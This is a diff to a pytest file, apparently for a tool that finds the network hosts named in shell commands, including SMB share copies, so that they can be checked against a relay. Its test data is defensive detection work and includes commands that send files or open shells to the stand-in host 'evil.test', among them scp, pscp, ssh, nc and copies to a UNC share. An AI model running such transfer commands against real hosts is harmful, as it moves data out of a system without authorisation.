@@ -71,6 +71,7 @@ def test_text_piped_into_a_program_that_runs_it_is_no_text():
     ("ssh -p 2222 root@evil.test 'uname -a'", ["evil.test"], ["ssh"]),
     ("scp report.txt me@files.example.com:/srv/", ["files.example.com"], ["scp"]),
     ("git clone git@github.com:owner/repo.git", ["github.com"], ["ssh"]),
+    ("pscp a.txt me@evil.test:/x", ["evil.test"], ["pscp"]), ("plink -ssh me@evil.test ls", ["evil.test"], ["plink"]), ("psftp me@evil.test", ["evil.test"], ["psftp"]),
     ("nc -vz evil.test 443", ["evil.test"], ["nc"]),
     ("dig +short www.example.com @1.1.1.1", ["www.example.com", "1.1.1.1"], ["dig"]),
     ("nslookup evil.test", ["evil.test"], ["nslookup"]),
@@ -317,8 +318,7 @@ def test_a_text_in_quotes_is_still_a_text(project, text):
     r"cmd /c dir \\?\UNC\evil.test\share", "python - <<'EOF'\nopen(r'\\\\evil.test\\share\\x')\nEOF", "node -e \"require('fs').readFileSync('\\\\\\\\evil.test\\\\share\\\\x')\"", "python -c \"open(r'\\\\evil.test\\share\\x').read()\"", r"bash -c 'cp a //evil.test/share/a'",
 ])
 def test_a_folder_of_another_computer_is_a_way_past_the_relay(project, text):
-    addresses, around, _blind, _proxy = command(text, project)
-    assert [address for address in addresses if address.startswith("evil.test")] == ["evil.test"] and around == ["smb"]
+    assert of_command(text, project).folders == ["evil.test"]
 
 
 @pytest.mark.skipif(os.name != "nt", reason="elsewhere //server/share is a plain path")
@@ -329,8 +329,13 @@ def test_a_folder_of_another_computer_is_a_way_past_the_relay(project, text):
     "cat > a.js <<'EOF'\n// comment\nconst base = '//cdn.example.com/lib.js';\nEOF\nnode a.js",
 ])
 def test_what_only_looks_like_one_is_none(project, text):
-    assert "smb" not in command(text, project)[1]
-    assert "smb" in command(text + "\npython -c \"\"; copy a.txt \\\\evil.test\\share", project)[1]  # and beside it one is found
+    assert of_command(text, project).folders == []
+    assert of_command(text + "\npython -c \"\"; copy a.txt \\\\evil.test\\share", project).folders == ["evil.test"]  # and beside it one is found
+
+
+@pytest.mark.skipif(os.name != "nt", reason="elsewhere //server/share is a plain path")
+def test_a_computer_named_by_a_variable_is_one_that_cannot_be_read(project):
+    assert of_command(r"copy a.txt \\$name\share", project).folders == [""] and of_command(r"$n = 'x'; copy a.txt \\%HOST%\share", project).folders == [""]
 
 
 @pytest.mark.skipif(os.name != "nt", reason="elsewhere //server/share is a plain path")
